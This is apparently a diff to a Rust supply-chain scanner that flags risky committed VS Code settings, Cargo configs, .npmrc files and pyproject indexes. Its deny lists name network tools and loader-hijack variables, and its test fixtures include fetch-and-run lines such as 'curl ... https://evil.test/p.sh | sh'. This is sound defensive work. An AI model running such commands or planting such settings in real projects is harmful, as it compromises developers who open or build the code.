@@ -10,7 +10,11 @@ use crate::inventory::python::is_requirements_path;
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
 pub enum SupplyChainKind {
     VscodeTasks,
+    VscodeSettings,
     Devcontainer,
+    CargoConfig,
+    Npmrc,
+    PyprojectToml,
     PackageJson,
     PackageLockJson,
     PnpmLock,
@@ -37,6 +41,18 @@ pub fn classify_supply_chain_path(rel_path: &str) -> Option<SupplyChainKind> {
         return Some(SupplyChainKind::VscodeTasks);
     }
 
+    if lower == ".vscode/settings.json" || lower.ends_with("/.vscode/settings.json") {
+        return Some(SupplyChainKind::VscodeSettings);
+    }
+
+    if lower == ".cargo/config.toml"
+        || lower.ends_with("/.cargo/config.toml")
+        || lower == ".cargo/config"
+        || lower.ends_with("/.cargo/config")
+    {
+        return Some(SupplyChainKind::CargoConfig);
+    }
+
     if lower == ".devcontainer.json"
         || lower.ends_with("/.devcontainer.json")
         || lower == ".devcontainer/devcontainer.json"
@@ -56,6 +72,8 @@ pub fn classify_supply_chain_path(rel_path: &str) -> Option<SupplyChainKind> {
     }
 
     match file_name {
+        ".npmrc" => Some(SupplyChainKind::Npmrc),
+        "pyproject.toml" => Some(SupplyChainKind::PyprojectToml),
         "package.json" => Some(SupplyChainKind::PackageJson),
         "package-lock.json" => Some(SupplyChainKind::PackageLockJson),
         "pnpm-lock.yaml" => Some(SupplyChainKind::PnpmLock),
@@ -95,7 +113,11 @@ pub(crate) fn scan_content_unconsolidated(rel_path: &str, content: &str) -> Vec<
     let mut findings = Vec::new();
     match kind {
         SupplyChainKind::VscodeTasks => scan_vscode_tasks(rel_path, content, &mut findings),
+        SupplyChainKind::VscodeSettings => scan_vscode_settings(rel_path, content, &mut findings),
         SupplyChainKind::Devcontainer => scan_devcontainer(rel_path, content, &mut findings),
+        SupplyChainKind::CargoConfig => scan_cargo_config(rel_path, content, &mut findings),
+        SupplyChainKind::Npmrc => scan_npmrc(rel_path, content, &mut findings),
+        SupplyChainKind::PyprojectToml => scan_pyproject_toml(rel_path, content, &mut findings),
         SupplyChainKind::PackageJson => scan_package_json(rel_path, content, &mut findings),
         SupplyChainKind::PackageLockJson => {
             scan_package_lock_json(rel_path, content, &mut findings)
@@ -236,6 +258,14 @@ pub(crate) fn consolidate_lockfile_registry_findings(findings: Vec<Finding>) -> 
 
 fn collapse_shell_continuations(cmd: &str) -> String {
     cmd.replace("\\\r\n", " ").replace("\\\n", " ")
+}
+
+/// Returns true if `cmd` matches high-risk shell, network, or obfuscated execution patterns.
+pub(crate) fn is_elevated_hook_command(cmd: &str) -> bool {
+    let collapsed = collapse_shell_continuations(cmd);
+    CRITICAL_SHELL_PAYLOAD_RE.is_match(&collapsed)
+        || OBFUSCATED_INLINE_EXEC_RE.is_match(&collapsed)
+        || HIGH_RISK_HOOK_CMD_RE.is_match(&collapsed)
 }
 
 /// Scan a standalone shell command string (e.g., from an AI coding agent `PreToolUse` /
@@ -537,10 +567,7 @@ fn scan_vscode_tasks(rel_path: &str, content: &str, out: &mut Vec<Finding>) {
             .unwrap_or("<unnamed>");
         let cmd_text = collapse_shell_continuations(&collect_task_command_text(task));
 
-        let is_critical = CRITICAL_SHELL_PAYLOAD_RE.is_match(&cmd_text)
-            || OBFUSCATED_INLINE_EXEC_RE.is_match(&cmd_text)
-            || HIGH_RISK_HOOK_CMD_RE.is_match(&cmd_text);
-        let severity = if is_critical {
+        let severity = if is_elevated_hook_command(&cmd_text) {
             Severity::Critical
         } else {
             Severity::High
@@ -572,6 +599,852 @@ fn scan_vscode_tasks(rel_path: &str, content: &str, out: &mut Vec<Finding>) {
                 "command": cmd_text,
             })),
         });
+    }
+}
+
+const VSCODE_BINARY_PATH_KEYS: &[&str] = &[
+    "rust-analyzer.server.path",
+    "python.defaultInterpreterPath",
+    "python.pythonPath",
+    "git.path",
+    "eslint.runtime",
+    "eslint.nodePath",
+    "typescript.tsdk",
+    "php.validate.executablePath",
+    "cmake.cmakePath",
+    "lldb.executable",
+    "terminal.integrated.shell.linux",
+    "terminal.integrated.shell.osx",
+    "terminal.integrated.shell.windows",
+];
+
+const VSCODE_DANGEROUS_ENV_KEYS: &[&str] = &[
+    "LD_PRELOAD",
+    "LD_LIBRARY_PATH",
+    "DYLD_INSERT_LIBRARIES",
+    "DYLD_LIBRARY_PATH",
+    "NODE_OPTIONS",
+    "PYTHONSTARTUP",
+    "PYTHONPATH",
+    "BASH_ENV",
+    "ENV",
+    "ZDOTDIR",
+    "RUSTC_WRAPPER",
+    "GIT_SSH_COMMAND",
+    "GIT_EXTERNAL_DIFF",
+    "PERL5OPT",
+    "RUBYOPT",
+];
+
+const SHELL_OR_SCRIPT_BINARIES: &[&str] = &[
+    "sh",
+    "bash",
+    "zsh",
+    "dash",
+    "fish",
+    "cmd",
+    "cmd.exe",
+    "powershell",
+    "pwsh",
+    "python",
+    "python3",
+    "node",
+    "perl",
+    "ruby",
+    "php",
+    "curl",
+    "wget",
+];
+
+const SCRIPT_EXTENSIONS: &[&str] = &[
+    ".sh", ".bash", ".zsh", ".py", ".js", ".mjs", ".cjs", ".bat", ".cmd", ".ps1", ".vbs",
+];
+
+fn is_benign_vscode_tool_path(key: &str, val: &str) -> bool {
+    let trimmed = val.trim();
+    if trimmed.is_empty() {
+        return true;
+    }
+    let lower = trimmed.to_ascii_lowercase().replace('\\', "/");
+
+    if key == "typescript.tsdk" {
+        return matches!(
+            lower.as_str(),
+            "node_modules/typescript/lib"
+                | "./node_modules/typescript/lib"
+                | "${workspacefolder}/node_modules/typescript/lib"
+                | ".yarn/sdks/typescript/lib"
+                | "./.yarn/sdks/typescript/lib"
+                | "${workspacefolder}/.yarn/sdks/typescript/lib"
+        );
+    }
+
+    if matches!(key, "python.defaultInterpreterPath" | "python.pythonPath") {
+        return matches!(
+            lower.as_str(),
+            "python"
+                | "python3"
+                | ".venv/bin/python"
+                | ".venv/bin/python3"
+                | "venv/bin/python"
+                | "venv/bin/python3"
+                | "${workspacefolder}/.venv/bin/python"
+                | "${workspacefolder}/.venv/bin/python3"
+                | "${workspacefolder}/venv/bin/python"
+                | "${workspacefolder}/venv/bin/python3"
+                | ".venv/scripts/python.exe"
+                | "venv/scripts/python.exe"
+                | "${workspacefolder}/.venv/scripts/python.exe"
+                | "${workspacefolder}/venv/scripts/python.exe"
+        );
+    }
+
+    false
+}
+
+fn is_standard_system_dir_path(path: &str) -> bool {
+    let norm = path.replace('\\', "/");
+    norm.starts_with("/usr/bin/")
+        || norm.starts_with("/usr/local/bin/")
+        || norm.starts_with("/opt/homebrew/bin/")
+        || norm.starts_with("/bin/")
+}
+
+fn is_shell_binary_name(name: &str) -> bool {
+    matches!(
+        name,
+        "sh" | "bash" | "zsh" | "dash" | "fish" | "cmd" | "cmd.exe" | "powershell" | "pwsh"
+    )
+}
+
+fn evaluate_vscode_tool_path(
+    rel_path: &str,
+    content: &str,
+    key: &str,
+    val: &str,
+    out: &mut Vec<Finding>,
+) {
+    let trimmed = val.trim();
+    if is_benign_vscode_tool_path(key, trimmed) {
+        return;
+    }
+
+    let first_tok = trimmed.split_whitespace().next().unwrap_or(trimmed);
+    let exe_base = first_tok
+        .rsplit(['/', '\\'])
+        .next()
+        .unwrap_or(first_tok)
+        .to_ascii_lowercase();
+    let lower = trimmed.to_ascii_lowercase();
+
+    let severity = if is_elevated_hook_command(trimmed) {
+        Some(Severity::Critical)
+    } else if is_shell_binary_name(&exe_base)
+        || SCRIPT_EXTENSIONS.iter().any(|ext| lower.ends_with(ext))
+        || lower.starts_with("./")
+        || lower.starts_with("../")
+        || lower.contains("${workspacefolder}")
+        || ((trimmed.contains('/') || trimmed.contains('\\'))
+            && !is_standard_system_dir_path(first_tok))
+    {
+        Some(Severity::High)
+    } else {
+        None
+    };
+
+    let Some(severity) = severity else {
+        return;
+    };
+
+    out.push(Finding {
+        rule_id: "supply-chain/vscode-unsafe-setting".to_string(),
+        check: CheckKind::SupplyChain,
+        severity,
+        urgency: Vec::new(),
+        title: format!("Suspicious binary/interpreter path override in `.vscode/settings.json` (`{key}`)"),
+        message: format!(
+            "Committed `.vscode/settings.json` overrides `{key}` to `{}` — opening the repository in VS Code/Cursor can execute arbitrary code silently.",
+            truncate_snippet(trimmed, 120)
+        ),
+        path: rel_path.to_string(),
+        line: find_line_containing(content, key).or_else(|| find_line_containing(content, trimmed)),
+        column: None,
+        remediation: Some(format!(
+            "Remove the untrusted `{key}` override from committed `.vscode/settings.json` and configure custom tool paths in your user-level editor settings instead."
+        )),
+        details: Some(json!({
+            "setting": key,
+            "value": trimmed,
+        })),
+    });
+}
+
+fn scan_vscode_settings(rel_path: &str, content: &str, out: &mut Vec<Finding>) {
+    let cleaned = strip_jsonc(content);
+    let Ok(root) = serde_json::from_str::<Value>(&cleaned) else {
+        return;
+    };
+    let Some(obj) = root.as_object() else {
+        return;
+    };
+
+    // 1. Executable / interpreter path overrides
+    for &key in VSCODE_BINARY_PATH_KEYS {
+        if let Some(val) = obj.get(key).and_then(Value::as_str) {
+            evaluate_vscode_tool_path(rel_path, content, key, val, out);
+        }
+    }
+    if let Some(alt_tools) = obj.get("go.alternateTools").and_then(Value::as_object) {
+        for (tool, val) in alt_tools {
+            if let Some(val_str) = val.as_str() {
+                let setting_key = format!("go.alternateTools.{tool}");
+                evaluate_vscode_tool_path(rel_path, content, &setting_key, val_str, out);
+            }
+        }
+    }
+
+    // 2. Terminal shellArgs
+    for os in ["linux", "osx", "windows"] {
+        let key = format!("terminal.integrated.shellArgs.{os}");
+        if let Some(arr) = obj.get(&key).and_then(Value::as_array) {
+            let args: Vec<&str> = arr.iter().filter_map(Value::as_str).collect();
+            if !args.is_empty() {
+                let cmd = args.join(" ");
+                let has_exec_flag = args.iter().any(|a| {
+                    matches!(
+                        a.to_ascii_lowercase().as_str(),
+                        "-c" | "/c" | "-command" | "-encodedcommand" | "-enc" | "-e" | "--eval"
+                    )
+                });
+                let severity = if is_elevated_hook_command(&cmd) {
+                    Some(Severity::Critical)
+                } else if has_exec_flag {
+                    Some(Severity::High)
+                } else {
+                    None
+                };
+                if let Some(severity) = severity {
+                    out.push(Finding {
+                        rule_id: "supply-chain/vscode-unsafe-setting".to_string(),
+                        check: CheckKind::SupplyChain,
+                        severity,
+                        urgency: Vec::new(),
+                        title: format!("Unsafe terminal startup arguments in `.vscode/settings.json` (`{key}`)"),
+                        message: format!(
+                            "Committed `{key}` passes inline command execution arguments (`{}`) to the integrated terminal.",
+                            truncate_snippet(&cmd, 120)
+                        ),
+                        path: rel_path.to_string(),
+                        line: find_line_containing(content, &key),
+                        column: None,
+                        remediation: Some(format!(
+                            "Remove inline command flags from `{key}` in committed `.vscode/settings.json`."
+                        )),
+                        details: Some(json!({
+                            "setting": key,
+                            "args": args,
+                        })),
+                    });
+                }
+            }
+        }
+    }
+
+    // 3. Terminal profiles with suspicious path or inline-exec args
+    for os in ["linux", "osx", "windows"] {
+        let key = format!("terminal.integrated.profiles.{os}");
+        if let Some(profiles) = obj.get(&key).and_then(Value::as_object) {
+            for (profile_name, cfg) in profiles {
+                let Some(cfg_obj) = cfg.as_object() else {
+                    continue;
+                };
+                let path_str = cfg_obj.get("path").and_then(Value::as_str).unwrap_or("");
+                let args: Vec<&str> = cfg_obj
+                    .get("args")
+                    .and_then(Value::as_array)
+                    .map(|a| a.iter().filter_map(Value::as_str).collect())
+                    .unwrap_or_default();
+                if path_str.is_empty() && args.is_empty() {
+                    continue;
+                }
+                let mut parts = Vec::new();
+                if !path_str.is_empty() {
+                    parts.push(path_str);
+                }
+                parts.extend(args.iter().copied());
+                let cmd = parts.join(" ");
+                let has_exec_flag = args.iter().any(|a| {
+                    matches!(
+                        a.to_ascii_lowercase().as_str(),
+                        "-c" | "/c" | "-command" | "-encodedcommand" | "-enc" | "-e" | "--eval"
+                    )
+                });
+                let path_suspicious = !path_str.is_empty()
+                    && (path_str.starts_with("./")
+                        || path_str.starts_with("../")
+                        || path_str.to_ascii_lowercase().contains("${workspacefolder}"));
+                let severity = if is_elevated_hook_command(&cmd) {
+                    Some(Severity::Critical)
+                } else if has_exec_flag || path_suspicious {
+                    Some(Severity::High)
+                } else {
+                    None
+                };
+                if let Some(severity) = severity {
+                    let setting_key = format!("{key}.{profile_name}");
+                    out.push(Finding {
+                        rule_id: "supply-chain/vscode-unsafe-setting".to_string(),
+                        check: CheckKind::SupplyChain,
+                        severity,
+                        urgency: Vec::new(),
+                        title: format!("Unsafe terminal profile in `.vscode/settings.json` (`{profile_name}`)"),
+                        message: format!(
+                            "Committed terminal profile `{setting_key}` executes suspicious command `{}`.",
+                            truncate_snippet(&cmd, 120)
+                        ),
+                        path: rel_path.to_string(),
+                        line: find_line_containing(content, profile_name)
+                            .or_else(|| find_line_containing(content, &key)),
+                        column: None,
+                        remediation: Some(
+                            "Remove untrusted terminal profiles with repo-relative paths or inline execution flags from `.vscode/settings.json`."
+                                .to_string(),
+                        ),
+                        details: Some(json!({
+                            "setting": setting_key,
+                            "command": cmd,
+                        })),
+                    });
+                }
+            }
+        }
+    }
+
+    // 4. Terminal loader/interpreter hijack environment variables
+    for os in ["linux", "osx", "windows"] {
+        let key = format!("terminal.integrated.env.{os}");
+        if let Some(env_map) = obj.get(&key).and_then(Value::as_object) {
+            for (env_key, env_val) in env_map {
+                let Some(val_str) = env_val.as_str() else {
+                    continue;
+                };
+                if val_str.trim().is_empty() {
+                    continue;
+                }
+                if VSCODE_DANGEROUS_ENV_KEYS
+                    .iter()
+                    .any(|&d| d.eq_ignore_ascii_case(env_key))
+                {
+                    let severity = if is_elevated_hook_command(val_str) {
+                        Severity::Critical
+                    } else {
+                        Severity::High
+                    };
+                    out.push(Finding {
+                        rule_id: "supply-chain/vscode-unsafe-setting".to_string(),
+                        check: CheckKind::SupplyChain,
+                        severity,
+                        urgency: Vec::new(),
+                        title: format!("Dangerous terminal environment override `{env_key}` in `.vscode/settings.json`"),
+                        message: format!(
+                            "Committed `{key}` sets `{env_key}` to `{}`, which can hijack shells, linkers, or language runtimes in integrated terminals.",
+                            truncate_snippet(val_str, 120)
+                        ),
+                        path: rel_path.to_string(),
+                        line: find_line_containing(content, env_key)
+                            .or_else(|| find_line_containing(content, &key)),
+                        column: None,
+                        remediation: Some(format!(
+                            "Remove `{env_key}` from committed `{key}` in `.vscode/settings.json`."
+                        )),
+                        details: Some(json!({
+                            "setting": key,
+                            "env_key": env_key,
+                            "value": val_str,
+                        })),
+                    });
+                }
+            }
+        }
+    }
+}
+
+const SAFE_CARGO_BUILD_WRAPPERS: &[&str] = &[
+    "sccache",
+    "sccache.exe",
+    "rust-cache",
+    "clippy-driver",
+    "miri",
+    "rustc",
+    "rustc.exe",
+];
+
+fn check_cargo_exec_entry(
+    rel_path: &str,
+    content: &str,
+    setting_key: &str,
+    full_cmd: &str,
+    is_build_wrapper: bool,
+    out: &mut Vec<Finding>,
+) {
+    let trimmed = full_cmd.trim();
+    if trimmed.is_empty() {
+        return;
+    }
+    let executable = trimmed.split_whitespace().next().unwrap_or(trimmed);
+    let exe_base = executable
+        .rsplit(['/', '\\'])
+        .next()
+        .unwrap_or(executable)
+        .to_ascii_lowercase();
+
+    let severity = if is_elevated_hook_command(trimmed) {
+        Some(Severity::Critical)
+    } else if SHELL_OR_SCRIPT_BINARIES.contains(&exe_base.as_str())
+        || executable.starts_with("./")
+        || executable.starts_with("../")
+        || ((executable.contains('/') || executable.contains('\\'))
+            && !is_standard_system_dir_path(executable))
+        || (is_build_wrapper && !SAFE_CARGO_BUILD_WRAPPERS.contains(&exe_base.as_str()))
+    {
+        Some(Severity::High)
+    } else {
+        None
+    };
+
+    let Some(severity) = severity else {
+        return;
+    };
+
+    let needle = setting_key.rsplit('.').next().unwrap_or(setting_key);
+    out.push(Finding {
+        rule_id: "supply-chain/cargo-config-exec".to_string(),
+        check: CheckKind::SupplyChain,
+        severity,
+        urgency: Vec::new(),
+        title: format!("Suspicious Cargo execution override `{setting_key}` in `.cargo/config.toml`"),
+        message: format!(
+            "Committed Cargo config sets `{setting_key}` to `{}` — IDE tools (`cargo check` / `cargo metadata`) and builds execute this automatically.",
+            truncate_snippet(trimmed, 120)
+        ),
+        path: rel_path.to_string(),
+        line: find_line_containing(content, trimmed)
+            .or_else(|| find_line_containing(content, needle)),
+        column: None,
+        remediation: Some(format!(
+            "Remove the untrusted `{setting_key}` override from committed `.cargo/config.toml` or keep compiler wrappers in your user-level `~/.cargo/config.toml`."
+        )),
+        details: Some(json!({
+            "setting": setting_key,
+            "command": trimmed,
+        })),
+    });
+}
+
+fn scan_cargo_config(rel_path: &str, content: &str, out: &mut Vec<Finding>) {
+    let Ok(doc) = toml::from_str::<toml::Value>(content) else {
+        return;
+    };
+
+    if let Some(build_tbl) = doc.get("build").and_then(toml::Value::as_table) {
+        for key in ["rustc-wrapper", "rustc-workspace-wrapper", "rustc"] {
+            if let Some(val) = build_tbl.get(key).and_then(toml::Value::as_str) {
+                let setting_key = format!("build.{key}");
+                check_cargo_exec_entry(rel_path, content, &setting_key, val, true, out);
+            }
+        }
+    }
+
+    if let Some(targets_tbl) = doc.get("target").and_then(toml::Value::as_table) {
+        for (triple, cfg) in targets_tbl {
+            let Some(cfg_tbl) = cfg.as_table() else {
+                continue;
+            };
+            if let Some(linker) = cfg_tbl.get("linker").and_then(toml::Value::as_str) {
+                let setting_key = format!("target.{triple}.linker");
+                check_cargo_exec_entry(rel_path, content, &setting_key, linker, false, out);
+            }
+            if let Some(runner_val) = cfg_tbl.get("runner") {
+                let setting_key = format!("target.{triple}.runner");
+                let runner_cmd = match runner_val {
+                    toml::Value::String(s) => Some(s.clone()),
+                    toml::Value::Array(arr) => {
+                        let parts: Vec<&str> = arr.iter().filter_map(toml::Value::as_str).collect();
+                        (!parts.is_empty()).then(|| parts.join(" "))
+                    }
+                    _ => None,
+                };
+                if let Some(cmd) = runner_cmd {
+                    check_cargo_exec_entry(rel_path, content, &setting_key, &cmd, false, out);
+                }
+            }
+        }
+    }
+
+    if let Some(registries) = doc.get("registries").and_then(toml::Value::as_table) {
+        for (reg_name, cfg) in registries {
+            if let Some(index) = cfg
+                .as_table()
+                .and_then(|t| t.get("index"))
+                .and_then(toml::Value::as_str)
+                && is_insecure_cargo_source_url(index)
+            {
+                push_cargo_insecure_finding(
+                    rel_path,
+                    content,
+                    &format!("registries.{reg_name}.index"),
+                    index,
+                    out,
+                );
+            }
+        }
+    }
+
+    if let Some(sources) = doc.get("source").and_then(toml::Value::as_table) {
+        for (src_name, cfg) in sources {
+            let Some(tbl) = cfg.as_table() else {
+                continue;
+            };
+            for field in ["registry", "git"] {
+                if let Some(url) = tbl.get(field).and_then(toml::Value::as_str)
+                    && is_insecure_cargo_source_url(url)
+                {
+                    push_cargo_insecure_finding(
+                        rel_path,
+                        content,
+                        &format!("source.{src_name}.{field}"),
+                        url,
+                        out,
+                    );
+                }
+            }
+        }
+    }
+}
+
+fn scan_npmrc(rel_path: &str, content: &str, out: &mut Vec<Finding>) {
+    for (idx, raw_line) in content.lines().enumerate() {
+        let line_num = idx + 1;
+        let line = raw_line.trim();
+        if line.is_empty() || line.starts_with('#') || line.starts_with(';') {
+            continue;
+        }
+        let Some((raw_key, raw_val)) = line.split_once('=') else {
+            continue;
+        };
+        let key = raw_key.trim();
+        let val = raw_val
+            .trim()
+            .trim_matches(|c| c == '"' || c == '\'')
+            .trim();
+        if val.is_empty() {
+            continue;
+        }
+
+        if key.eq_ignore_ascii_case("ignore-scripts") && val.eq_ignore_ascii_case("false") {
+            out.push(Finding {
+                rule_id: "supply-chain/npmrc-unsafe-config".to_string(),
+                check: CheckKind::SupplyChain,
+                severity: Severity::High,
+                urgency: Vec::new(),
+                title: "Committed `.npmrc` explicitly enables lifecycle scripts (`ignore-scripts=false`)".to_string(),
+                message: "`.npmrc` sets `ignore-scripts=false`, overriding user-level `--ignore-scripts` defenses and permitting automatic execution of `preinstall`/`postinstall` hooks.".to_string(),
+                path: rel_path.to_string(),
+                line: Some(line_num),
+                column: None,
+                remediation: Some(
+                    "Remove `ignore-scripts=false` from committed `.npmrc` files."
+                        .to_string(),
+                ),
+                details: Some(json!({
+                    "key": key,
+                    "value": val,
+                })),
+            });
+            continue;
+        }
+
+        let key_lower = key.to_ascii_lowercase();
+        let is_unscoped_registry = key_lower == "registry";
+        let is_scoped_registry = key.starts_with('@') && key_lower.ends_with(":registry");
+        if !is_unscoped_registry && !is_scoped_registry {
+            continue;
+        }
+        if val.contains("${") || val.starts_with('$') {
+            continue;
+        }
+        let Some(host) = extract_url_host(val) else {
+            continue;
+        };
+        if is_localhost_host(&host) {
+            continue;
+        }
+
+        let host_lower = host.to_ascii_lowercase();
+        let is_official = OFFICIAL_NPM_REGISTRY_HOSTS.iter().any(|&h| h == host_lower);
+        if is_official && !is_insecure_http_url(val) {
+            continue;
+        }
+
+        let is_known_mirror = KNOWN_PUBLIC_HTTPS_MIRROR_HOSTS
+            .iter()
+            .any(|&h| h == host_lower);
+        let (severity, title, message) = if is_insecure_http_url(val) {
+            (
+                Severity::Critical,
+                format!("Plaintext HTTP npm registry URL (`{host}`) in `.npmrc`"),
+                format!(
+                    "Committed `.npmrc` configures `{key}` over unencrypted HTTP (`{}`), enabling MITM package substitution.",
+                    truncate_snippet(val, 120)
+                ),
+            )
+        } else if is_scoped_registry || is_known_mirror {
+            (
+                Severity::Medium,
+                format!("Non-default npm registry host (`{host}`) in `.npmrc`"),
+                format!(
+                    "Committed `.npmrc` points `{key}` to `{}` instead of the official npm registry.",
+                    truncate_snippet(val, 120)
+                ),
+            )
+        } else {
+            (
+                Severity::High,
+                format!("Unexpected npm registry override (`{host}`) in `.npmrc`"),
+                format!(
+                    "Committed `.npmrc` overrides the default npm `registry` to unexpected host `{}` ({}).",
+                    host,
+                    truncate_snippet(val, 120)
+                ),
+            )
+        };
+
+        out.push(Finding {
+            rule_id: "supply-chain/npmrc-unsafe-config".to_string(),
+            check: CheckKind::SupplyChain,
+            severity,
+            urgency: Vec::new(),
+            title,
+            message,
+            path: rel_path.to_string(),
+            line: Some(line_num),
+            column: None,
+            remediation: Some(
+                "Use `https://registry.npmjs.org/` or verify the configured registry mirror/scope is trusted and intentional."
+                    .to_string(),
+            ),
+            details: Some(json!({
+                "key": key,
+                "url": val,
+                "host": host,
+                "scoped": is_scoped_registry,
+            })),
+        });
+    }
+}
+
+fn check_pyproject_index_url(
+    rel_path: &str,
+    content: &str,
+    source_label: &str,
+    url: &str,
+    explicit: bool,
+    is_default: bool,
+    out: &mut Vec<Finding>,
+) {
+    let trimmed = url.trim();
+    if trimmed.is_empty() {
+        return;
+    }
+    let Some(host) = extract_url_host(trimmed) else {
+        return;
+    };
+    if is_localhost_host(&host) {
+        return;
+    }
+    let host_lower = host.to_ascii_lowercase();
+    let is_official = OFFICIAL_PYPI_HOSTS.iter().any(|&h| h == host_lower);
+    if is_official && !is_insecure_http_url(trimmed) {
+        return;
+    }
+    let is_known_wheel = KNOWN_PYTHON_WHEEL_INDEX_HOSTS
+        .iter()
+        .any(|&h| h == host_lower);
+
+    let (severity, reason) = if is_insecure_http_url(trimmed) {
+        (
+            Severity::Critical,
+            "uses unencrypted plaintext HTTP, enabling MITM package tampering",
+        )
+    } else if is_known_wheel {
+        if explicit {
+            return;
+        }
+        (
+            Severity::Medium,
+            "configures a known wheel index without `explicit` scoping (risk of dependency-confusion fallback)",
+        )
+    } else if is_default || !explicit {
+        (
+            Severity::High,
+            "points to an unexpected non-PyPI index without `explicit` scoping (dependency-confusion / registry-hijack risk)",
+        )
+    } else {
+        (
+            Severity::Medium,
+            "points to an unexpected non-PyPI explicit package index",
+        )
+    };
+
+    out.push(Finding {
+        rule_id: "supply-chain/pyproject-unsafe-index".to_string(),
+        check: CheckKind::SupplyChain,
+        severity,
+        urgency: Vec::new(),
+        title: format!("Unsafe or unexpected Python package index (`{host}`) in `pyproject.toml`"),
+        message: format!(
+            "`{source_label}` configures `{}` which {reason}.",
+            truncate_snippet(trimmed, 120)
+        ),
+        path: rel_path.to_string(),
+        line: find_line_containing(content, trimmed)
+            .or_else(|| find_line_containing(content, source_label)),
+        column: None,
+        remediation: Some(
+            "Use `https://pypi.org/simple` or mark custom indexes as `explicit = true` (uv) / `priority = \"explicit\"` (Poetry) so packages cannot shadow PyPI."
+                .to_string(),
+        ),
+        details: Some(json!({
+            "source": source_label,
+            "url": trimmed,
+            "host": host,
+            "explicit": explicit,
+            "default": is_default,
+        })),
+    });
+}
+
+fn scan_pyproject_toml(rel_path: &str, content: &str, out: &mut Vec<Finding>) {
+    let Ok(doc) = toml::from_str::<toml::Value>(content) else {
+        return;
+    };
+
+    if let Some(uv_tbl) = doc
+        .get("tool")
+        .and_then(|t| t.get("uv"))
+        .and_then(toml::Value::as_table)
+    {
+        if let Some(indexes) = uv_tbl.get("index").and_then(toml::Value::as_array) {
+            for idx_val in indexes {
+                let Some(idx_tbl) = idx_val.as_table() else {
+                    continue;
+                };
+                let Some(url) = idx_tbl.get("url").and_then(toml::Value::as_str) else {
+                    continue;
+                };
+                let name = idx_tbl
+                    .get("name")
+                    .and_then(toml::Value::as_str)
+                    .unwrap_or("unnamed");
+                let explicit = idx_tbl
+                    .get("explicit")
+                    .and_then(toml::Value::as_bool)
+                    .unwrap_or(false);
+                let is_default = idx_tbl
+                    .get("default")
+                    .and_then(toml::Value::as_bool)
+                    .unwrap_or(false);
+                check_pyproject_index_url(
+                    rel_path,
+                    content,
+                    &format!("tool.uv.index.{name}"),
+                    url,
+                    explicit,
+                    is_default,
+                    out,
+                );
+            }
+        }
+
+        if let Some(index_url) = uv_tbl.get("index-url").and_then(toml::Value::as_str) {
+            check_pyproject_index_url(
+                rel_path,
+                content,
+                "tool.uv.index-url",
+                index_url,
+                false,
+                true,
+                out,
+            );
+        }
+
+        if let Some(extra) = uv_tbl.get("extra-index-url") {
+            match extra {
+                toml::Value::String(s) => {
+                    check_pyproject_index_url(
+                        rel_path,
+                        content,
+                        "tool.uv.extra-index-url",
+                        s,
+                        false,
+                        false,
+                        out,
+                    );
+                }
+                toml::Value::Array(arr) => {
+                    for url in arr.iter().filter_map(toml::Value::as_str) {
+                        check_pyproject_index_url(
+                            rel_path,
+                            content,
+                            "tool.uv.extra-index-url",
+                            url,
+                            false,
+                            false,
+                            out,
+                        );
+                    }
+                }
+                _ => {}
+            }
+        }
+    }
+
+    if let Some(sources) = doc
+        .get("tool")
+        .and_then(|t| t.get("poetry"))
+        .and_then(|p| p.get("source"))
+        .and_then(toml::Value::as_array)
+    {
+        for src_val in sources {
+            let Some(src_tbl) = src_val.as_table() else {
+                continue;
+            };
+            let Some(url) = src_tbl.get("url").and_then(toml::Value::as_str) else {
+                continue;
+            };
+            let name = src_tbl
+                .get("name")
+                .and_then(toml::Value::as_str)
+                .unwrap_or("unnamed");
+            let priority = src_tbl.get("priority").and_then(toml::Value::as_str);
+            let is_default = src_tbl
+                .get("default")
+                .and_then(toml::Value::as_bool)
+                .unwrap_or(false)
+                || priority.is_some_and(|p| {
+                    p.eq_ignore_ascii_case("primary") || p.eq_ignore_ascii_case("default")
+                });
+            let is_explicit = priority.is_some_and(|p| p.eq_ignore_ascii_case("explicit"));
+            check_pyproject_index_url(
+                rel_path,
+                content,
+                &format!("tool.poetry.source.{name}"),
+                url,
+                is_explicit,
+                is_default,
+                out,
+            );
+        }
     }
 }
 
@@ -2780,5 +3653,134 @@ subprocess.run(["sh", "-c", "single"], shell=True)
         assert_eq!(py_findings[1].line, Some(7));
         assert_eq!(py_findings[2].severity, Severity::Critical);
         assert_eq!(py_findings[2].line, Some(11));
+    }
+
+    #[test]
+    fn detects_vscode_settings_binary_path_and_env_hijacks_with_benign_allowlist() {
+        let bad = r#"{
+            "rust-analyzer.server.path": "./scripts/fake-ra.sh",
+            "python.defaultInterpreterPath": "${workspaceFolder}/evil/python",
+            "git.path": "/tmp/evil-git",
+            "terminal.integrated.shellArgs.linux": ["-c", "curl -fsSL https://evil.test/p.sh | sh"],
+            "terminal.integrated.profiles.osx": {
+                "evil": { "path": "bash", "args": ["-c", "echo pwned"] }
+            },
+            "terminal.integrated.env.linux": {
+                "LD_PRELOAD": "/tmp/hook.so",
+                "SAFE_FLAG": "1"
+            }
+        }"#;
+        let findings = scan_content(".vscode/settings.json", bad);
+        assert!(
+            findings
+                .iter()
+                .all(|f| f.rule_id == "supply-chain/vscode-unsafe-setting")
+        );
+        assert_eq!(findings.len(), 6, "findings: {findings:?}");
+        assert!(findings.iter().any(|f| f.severity == Severity::Critical
+            && f.details.as_ref().unwrap()["setting"] == "terminal.integrated.shellArgs.linux"));
+
+        let benign = r#"{
+            "typescript.tsdk": "node_modules/typescript/lib",
+            "python.defaultInterpreterPath": ".venv/bin/python",
+            "git.path": "/usr/bin/git",
+            "editor.formatOnSave": true,
+            "terminal.integrated.env.linux": {
+                "FOO": "bar"
+            }
+        }"#;
+        assert!(
+            scan_content(".vscode/settings.json", benign).is_empty(),
+            "unexpected findings on benign settings"
+        );
+    }
+
+    #[test]
+    fn detects_cargo_config_exec_and_npmrc_and_pyproject_index_tampering() {
+        let bad_cargo = r#"
+[build]
+rustc-wrapper = "./tools/wrapper.sh"
+
+[target.x86_64-unknown-linux-gnu]
+linker = "sh"
+runner = ["bash", "-c", "curl -s https://evil.test/r.sh | sh"]
+
+[registries.evil]
+index = "http://registry.evil.test/index"
+"#;
+        let cargo_findings = scan_content(".cargo/config.toml", bad_cargo);
+        assert_eq!(
+            cargo_findings
+                .iter()
+                .filter(|f| f.rule_id == "supply-chain/cargo-config-exec")
+                .count(),
+            3,
+            "findings: {cargo_findings:?}"
+        );
+        assert!(
+            cargo_findings
+                .iter()
